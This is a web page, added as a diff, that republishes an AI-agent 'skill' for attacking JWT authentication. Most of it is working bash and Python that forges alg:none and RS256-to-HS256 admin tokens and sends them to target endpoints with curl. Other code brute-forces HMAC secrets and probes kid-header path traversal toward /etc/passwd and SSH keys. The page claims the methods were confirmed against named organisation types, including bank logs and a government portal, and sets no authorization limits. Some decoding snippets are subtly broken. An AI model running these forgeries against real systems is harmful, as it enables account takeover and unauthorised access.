@@ -1,0 +1,247 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Decode, forge, brute JWTs when Bearer auth header is seen.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>JWT Attack Skill · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>JWT Attack Skill</h1>
+<p class="lede">Decode, forge, brute JWTs when Bearer auth header is seen.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-jwt-attack-d6300b8d55/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-jwt-attack-d6300b8d55-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/jwt-attack/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/jwt-attack/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Complete JWT attack methodology — decode without verification, algorithm confusion (alg:none, RS256→HS256), weak secret brute force (hashcat/john/simple), kid injection, expired token reuse, and hardcoded JWT extraction from JS bundles. Confirmed on enterprise-portal (JWT-based sessions), fintech-processor (315 JWT tokens in Efí bank logs), fitness-chain (3 JWT sessions with 2027 expiry), delivery-platform (hardcoded JWTs in JS bundles), and gov-finance-portal (JWT secret leaked in Vite source).</p><h4>When to Use</h4><ul><li>API uses <code>Authorization: Bearer eyJ...</code> headers.</li><li>JavaScript bundles contain <code>eyJ...</code> token patterns.</li><li>After <code>js-secrets-extraction</code> finds JWT tokens.</li><li>After <code>api-noauth-hunt</code> needs token forging for auth bypass.</li><li>Cookies contain <code>jwt=</code>, <code>token=</code>, or <code>session=</code> with base64-encoded values.</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl, python3.</li><li>JWT token to attack (from recon).</li><li>For brute force: <code>hashcat</code> or <code>john</code> for high-speed cracking (optional).</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Decode JWT without verification
+echo &quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dozjgNryP4J3jVmNHl0w5N_XgL0n3I9PlFUP0THsR8U&quot; | python3 -c &quot;
+import sys, base64, json
+parts = sys.stdin.read().strip().split(&#x27;.&#x27;)
+if len(parts) == 3:
+    for i, part in enumerate(parts[:2]):
+        try:
+            padded = part + &#x27;=&#x27; * (4 - len(part) % 4)
+            decoded = base64.urlsafe_b64decode(padded)
+            print(f&#x27;--- Part {i} ---&#x27;)
+            print(json.dumps(json.loads(decoded), indent=2))
+        except: print(f&#x27;Part {i}: {part[:50]}... (non-JSON)&#x27;)
+&quot;
+
+# Test alg:none attack
+python3 -c &quot;
+import base64, json
+header = base64.urlsafe_b64encode(json.dumps({&#x27;alg&#x27;:&#x27;none&#x27;,&#x27;typ&#x27;:&#x27;JWT&#x27;}).encode()).rstrip(b&#x27;=&#x27;).decode()
+payload = base64.urlsafe_b64encode(json.dumps({&#x27;admin&#x27;:True,&#x27;sub&#x27;:&#x27;admin&#x27;}).encode()).rstrip(b&#x27;=&#x27;).decode()
+print(f&#x27;{header}.{payload}.&#x27;)
+&quot;</code></pre><h4>Quick Reference</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Attack</th><th scope="col" style="text-align:left">Prerequisites</th><th scope="col" style="text-align:left">Impact</th><th scope="col" style="text-align:left">Difficulty</th></tr></thead><tbody><tr><td style="text-align:left">alg:none</td><td style="text-align:left">Server accepts <code>alg: &quot;none&quot;</code></td><td style="text-align:left">Full admin access</td><td style="text-align:left">Easy</td></tr><tr><td style="text-align:left">RS256→HS256</td><td style="text-align:left">JWT signed with RS256</td><td style="text-align:left">Full admin access</td><td style="text-align:left">Medium (need public key)</td></tr><tr><td style="text-align:left">Weak HMAC secret</td><td style="text-align:left">HS256 with weak secret</td><td style="text-align:left">Full admin access</td><td style="text-align:left">Medium (need to crack)</td></tr><tr><td style="text-align:left">kid injection</td><td style="text-align:left">Server trusts <code>kid</code> header</td><td style="text-align:left">RCE/LFI</td><td style="text-align:left">Hard</td></tr><tr><td style="text-align:left">Expired token reuse</td><td style="text-align:left">Server doesn&#x27;t validate <code>exp</code></td><td style="text-align:left">Session persistence</td><td style="text-align:left">Trivial</td></tr><tr><td style="text-align:left">Hardcoded JWT</td><td style="text-align:left">JWT found in JS/source</td><td style="text-align:left">Whatever the JWT grants</td><td style="text-align:left">Trivial</td></tr></tbody></table></div><h4>Procedure</h4><h5>Phase 1 — JWT Decode &amp; Analysis</h5><pre><code class="language-bash">JWT=&quot;$1&quot;
+
+echo &quot;[*] JWT analysis&quot;
+
+# Split and decode
+HEADER=$(echo &quot;$JWT&quot; | cut -d. -f1)
+PAYLOAD=$(echo &quot;$JWT&quot; | cut -d. -f2)
+SIGNATURE=$(echo &quot;$JWT&quot; | cut -d. -f3)
+
+echo &quot;Header:&quot;
+echo &quot;$HEADER&quot; | python3 -c &quot;
+import sys, base64, json
+padded = sys.stdin.read().strip() + &#x27;=&#x27; * (4 - len(sys.stdin.read().strip()) % 4)
+try:
+    d = json.loads(base64.urlsafe_b64decode(padded))
+    print(json.dumps(d, indent=2))
+except: print(&#x27;  (not valid base64 JSON)&#x27;)
+&quot;
+
+echo &quot;Payload:&quot;
+echo &quot;$PAYLOAD&quot; | python3 -c &quot;
+import sys, base64, json
+padded = sys.stdin.read().strip() + &#x27;=&#x27; * (4 - len(sys.stdin.read().strip()) % 4)
+try:
+    d = json.loads(base64.urlsafe_b64decode(padded))
+    for k, v in d.items():
+        if k in (&#x27;exp&#x27;, &#x27;iat&#x27;, &#x27;nbf&#x27;):
+            from datetime import datetime, timezone
+            dt = datetime.fromtimestamp(v, tz=timezone.utc)
+            print(f&#x27;  {k}: {v} ({dt})&#x27;)
+        else:
+            print(f&#x27;  {k}: {v}&#x27;)
+except: print(&#x27;  (not valid base64 JSON)&#x27;)
+&quot;
+
+# Check expiration
+EXP=$(echo &quot;$JWT&quot; | cut -d. -f2 | python3 -c &quot;
+import sys, base64, json
+padded = sys.stdin.read().strip() + &#x27;=&#x27; * (4 - len(sys.stdin.read().strip()) % 4)
+d = json.loads(base64.urlsafe_b64decode(padded))
+print(d.get(&#x27;exp&#x27;, &#x27;no-expiry&#x27;))
+&quot; 2&gt;/dev/null)
+
+if [[ &quot;$EXP&quot; == &quot;no-expiry&quot; ]]; then
+  echo &quot;[!] Token has NO expiration — permanent access&quot;
+else
+  NOW=$(date +%s)
+  if [[ &quot;$EXP&quot; -gt &quot;$NOW&quot; ]]; then
+    REMAINING=$((EXP - NOW))
+    DAYS=$((REMAINING / 86400))
+    echo &quot;[+] Token valid for ${DAYS} more days (expires $(date -d @$EXP))&quot;
+  else
+    echo &quot;[-] Token EXPIRED $(date -d @$EXP)&quot;
+  fi
+fi</code></pre><h5>Phase 2 — alg:none Attack</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+ENDPOINT=&quot;$2&quot;    # Authenticated endpoint to test
+ORIGINAL_JWT=&quot;$3&quot;  # Any valid JWT to extract claims from
+
+echo &quot;[*] alg:none attack&quot;
+
+# Extract payload from original JWT
+PAYLOAD=$(echo &quot;$ORIGINAL_JWT&quot; | cut -d. -f2)
+
+# Forge token with alg=none
+FORGED_HEADER=$(echo -n &#x27;{&quot;alg&quot;:&quot;none&quot;,&quot;typ&quot;:&quot;JWT&quot;}&#x27; | base64 -w0 | tr &#x27;+/&#x27; &#x27;-_&#x27; | tr -d &#x27;=&#x27;)
+FORGED_TOKEN=&quot;${FORGED_HEADER}.${PAYLOAD}.&quot;
+
+echo &quot;  Forged token: ${FORGED_TOKEN:0:80}...&quot;
+
+# Test
+RESP=$(curl -sk --max-time 10 --connect-timeout 10 &quot;$TARGET$ENDPOINT&quot; \
+  -H &quot;Authorization: Bearer $FORGED_TOKEN&quot; \
+  -o /dev/null -w &quot;%{http_code}&quot; 2&gt;/dev/null)
+
+if [[ &quot;$RESP&quot; == &quot;200&quot; ]]; then
+  echo &quot;  [CRITICAL] alg:none ACCEPTED — full admin access!&quot;
+else
+  echo &quot;  [-] alg:none rejected (HTTP $RESP)&quot;
+fi</code></pre><h5>Phase 3 — RS256→HS256 Key Confusion</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+ENDPOINT=&quot;$2&quot;
+PUBLIC_KEY_FILE=&quot;$3&quot;  # RSA public key (PEM), from /.well-known/jwks.json or source leak
+
+echo &quot;[*] RS256→HS256 key confusion attack&quot;
+
+# Convert public key to symmetric key (the attack: HS256 uses the PUBLIC key as HMAC secret)
+JWT_TOOL=$(python3 -c &quot;
+import jwt, sys
+
+# Read public key
+with open(&#x27;$PUBLIC_KEY_FILE&#x27;) as f:
+    pubkey = f.read()
+
+# Forge admin token
+payload = {&#x27;admin&#x27;: True, &#x27;sub&#x27;: &#x27;admin&#x27;, &#x27;iat&#x27;: $(date +%s)}
+try:
+    forged = jwt.encode(payload, pubkey, algorithm=&#x27;HS256&#x27;)
+    print(forged)
+except Exception as e:
+    print(f&#x27;Error: {e}&#x27;, file=sys.stderr)
+&quot; 2&gt;/dev/null)
+
+if [[ -n &quot;$JWT_TOOL&quot; ]] &amp;&amp; ! echo &quot;$JWT_TOOL&quot; | grep -q &quot;Error&quot;; then
+  echo &quot;  Forged token: ${JWT_TOOL:0:80}...&quot;
+  RESP=$(curl -sk --max-time 10 --connect-timeout 10 &quot;$TARGET$ENDPOINT&quot; \
+    -H &quot;Authorization: Bearer $JWT_TOOL&quot; \
+    -o /dev/null -w &quot;%{http_code}&quot; 2&gt;/dev/null)
+  [[ &quot;$RESP&quot; == &quot;200&quot; ]] &amp;&amp; echo &quot;  [CRITICAL] RS256→HS256 confusion ACCEPTED!&quot;
+else
+  echo &quot;  [-] Forging failed (check public key format)&quot;
+fi</code></pre><h5>Phase 4 — Weak HMAC Secret Brute Force</h5><pre><code class="language-bash">JWT=&quot;$1&quot;
+WORDLIST=&quot;${2:-/usr/share/wordlists/rockyou.txt}&quot;
+
+echo &quot;[*] Quick HS256 secret brute force&quot;
+
+# Fast Python brute force (top 1000 passwords)
+echo &quot;$JWT&quot; | python3 -c &quot;
+import sys, hmac, hashlib, base64, json
+
+jwt = sys.stdin.read().strip()
+header_b64, payload_b64, sig_b64 = jwt.split(&#x27;.&#x27;)
+header = json.loads(base64.urlsafe_b64decode(header_b64 + &#x27;==&#x27;))
+
+if header.get(&#x27;alg&#x27;) != &#x27;HS256&#x27;:
+    print(&#x27;[-] Not HS256 — algorithm is:&#x27;, header.get(&#x27;alg&#x27;))
+    sys.exit(0)
+
+# Top secrets to try
+secrets = [&#x27;secret&#x27;, &#x27;jwt_secret&#x27;, &#x27;key&#x27;, &#x27;password&#x27;, &#x27;admin&#x27;, &#x27;changeme&#x27;,
+           &#x27;SuperSecret&#x27;, &#x27;mysecretkey&#x27;, &#x27;123456&#x27;, &#x27;jwt&#x27;, &#x27;token&#x27;,
+           &#x27;app_secret&#x27;, &#x27;secret_key&#x27;, &#x27;auth_token&#x27;, &#x27;private_key&#x27;]
+
+for secret in secrets:
+    sig = base64.urlsafe_b64encode(
+        hmac.new(secret.encode(), f&#x27;{header_b64}.{payload_b64}&#x27;.encode(), hashlib.sha256).digest()
+    ).rstrip(b&#x27;=&#x27;).decode()
+    if sig == sig_b64:
+        print(f&#x27;[CRACKED] Secret: {secret}&#x27;)
+        break
+else:
+    print(&#x27;[-] Not in top-15 list&#x27;)
+
+# Also try from wordlist (first 5000 lines)
+try:
+    with open(&#x27;$WORDLIST&#x27;, &#x27;rb&#x27;) as f:
+        for i, line in enumerate(f):
+            if i &gt;= 5000: break
+            secret = line.strip()
+            sig = base64.urlsafe_b64encode(
+                hmac.new(secret, f&#x27;{header_b64}.{payload_b64}&#x27;.encode(), hashlib.sha256).digest()
+            ).rstrip(b&#x27;=&#x27;).decode()
+            if sig == sig_b64:
+                print(f&#x27;[CRACKED from wordlist] Secret: {secret.decode()}&#x27;)
+                break
+    else:
+        print(&#x27;[-] Not in first 5000 wordlist entries&#x27;)
+except FileNotFoundError:
+    print(&#x27;[-] Wordlist not found at $WORDLIST&#x27;)
+&quot;</code></pre><h5>Phase 5 — Kid Injection (path traversal / SQLi)</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+ENDPOINT=&quot;$2&quot;
+
+echo &quot;[*] kid header injection test&quot;
+
+# Test path traversal in kid header
+for KID in &quot;../../../../etc/passwd&quot; &quot;../../.ssh/id_rsa&quot; &quot;file:///etc/passwd&quot;; do
+  FORGED_HEADER=$(echo -n &quot;{\&quot;alg\&quot;:\&quot;HS256\&quot;,\&quot;typ\&quot;:\&quot;JWT\&quot;,\&quot;kid\&quot;:\&quot;$KID\&quot;}&quot; | base64 -w0 | tr &#x27;+/&#x27; &#x27;-_&#x27; | tr -d &#x27;=&#x27;)
+  FORGED_TOKEN=&quot;${FORGED_HEADER}.$(echo -n &#x27;{&quot;test&quot;:1}&#x27; | base64 -w0 | tr &#x27;+/&#x27; &#x27;-_&#x27; | tr -d &#x27;=&#x27;).dGVzdA&quot;
+
+  RESP=$(curl -sk --max-time 5 --connect-timeout 5 &quot;$TARGET$ENDPOINT&quot; \
+    -H &quot;Authorization: Bearer $FORGED_TOKEN&quot; \
+    -o /dev/null -w &quot;%{http_code}&quot; 2&gt;/dev/null)
+
+  [[ &quot;$RESP&quot; == &quot;500&quot; ]] &amp;&amp; echo &quot;  [POTENTIAL] kid=$KID → HTTP $RESP (server error — may indicate processing)&quot;
+  sleep 0.3
+done</code></pre><h4>Pitfalls</h4><ul><li><strong>alg:none is rare.</strong> Most JWT libraries reject it by default since 2017. But legacy apps exist.</li><li><strong>RS256→HS256 requires the PUBLIC key.</strong> This is usually available at <code>/.well-known/jwks.json</code> or in JS bundles.</li><li><strong>Brute force is slow in Python.</strong> Use <code>hashcat -m 16500</code> for HS256 or <code>john</code> for production-speed cracking.</li><li><strong>Laravel Passport uses <code>jti</code> validation.</strong> Even if you forge a valid JWT, Passport checks if the <code>jti</code> (JWT ID) exists in the database.</li><li><strong>Auth0/Firebase use JWKS.</strong> The server fetches the public key from <code>/.well-known/jwks.json</code> — alg:none won&#x27;t work because the server always verifies with the public key.</li></ul><h4>Verification</h4><ul><li>alg:none: The forged token MUST access a protected resource returning HTTP 200.</li><li>RS256→HS256: The forged token MUST pass server verification using the public key as HMAC secret.</li><li>HS256 brute force: The cracked secret MUST produce a valid signature for a modified payload.</li><li>Hardcoded JWT: The token MUST be tested against the API to confirm it still works.</li><li>Kid injection: Server MUST return a different error for injected kids vs invalid signature (indicates kid processing).</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/jwt-attack">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>jwt-attack</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 6a0172ee214f3c1419aefe8978fb0bc04b340cbb43826837ab9293dc63d50d40</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
